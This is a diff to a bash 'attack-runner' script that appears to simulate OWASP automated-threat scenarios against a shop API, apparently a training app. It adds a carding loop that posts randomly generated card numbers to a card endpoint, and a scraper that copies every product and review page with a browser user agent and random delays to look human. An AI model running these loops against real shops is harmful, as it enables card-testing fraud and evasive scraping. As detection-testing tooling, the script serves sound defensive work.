@@ -31,6 +31,8 @@
 #   abuse_coupon_guess        — Trying discount codes on a basket (OAT-002)
 #   abuse_basket_hoard        — Putting the whole stock in baskets so nobody can buy it (OAT-021)
 #   abuse_reset_guess         — Guessing the security answer that resets someone's password (OAT-007)
+#   abuse_carding             — Trying card after card on one account, to see which work (OAT-001)
+#   abuse_scraping            — Copying the catalogue at a reader's pace (OAT-011)
 #
 set -euo pipefail
 
@@ -613,6 +615,27 @@ scenario_abuse_reset_guess() {
     done
 }
 
+scenario_abuse_carding() {
+    blue "[*] Abuse: testing card numbers"
+    own_session
+    for i in $(seq 1 30); do
+        CARD="4000000000$(printf '%06d' $((RANDOM % 1000000)))"  # made up: the shop only looks at the length
+        echo "  card $i -> $(send POST /api/Cards/ "{\"fullName\":\"A Name\",\"cardNum\":$CARD,\"expMonth\":\"12\",\"expYear\":\"2099\"}" "$TOKEN" | tail -1)"
+        pause 2 6
+    done
+}
+
+scenario_abuse_scraping() {
+    blue "[*] Abuse: copying the catalogue"
+    curl -s -A "$BROWSER" -o /dev/null "${TARGET}/rest/products/search?q=" || true
+    for PRODUCT in $(shuf -i 1-46); do
+        for PAGE in "/api/Products/$PRODUCT" "/rest/products/$PRODUCT/reviews"; do
+            curl -s -A "$BROWSER" -o /dev/null -w "  GET $PAGE -> %{http_code}\n" "${TARGET}$PAGE" || true
+        done
+        pause 2 7
+    done
+}
+
 usage() {
     echo "Usage: attack-runner <scenario>"
     echo ""
@@ -644,6 +667,8 @@ usage() {
     echo "  abuse_coupon_guess       Trying discount codes"
     echo "  abuse_basket_hoard       Putting the whole stock in a basket"
     echo "  abuse_reset_guess        Guessing the security answer that resets a password"
+    echo "  abuse_carding            Trying card after card on one account"
+    echo "  abuse_scraping           Copying the catalogue at a reader's pace"
     exit 1
 }
 
@@ -675,5 +700,7 @@ case "$1" in
     abuse_coupon_guess)       scenario_abuse_coupon_guess ;;
     abuse_basket_hoard)       scenario_abuse_basket_hoard ;;
     abuse_reset_guess)        scenario_abuse_reset_guess ;;
+    abuse_carding)            scenario_abuse_carding ;;
+    abuse_scraping)           scenario_abuse_scraping ;;
     *)                        red "Unknown scenario: $1"; usage ;;
 esac
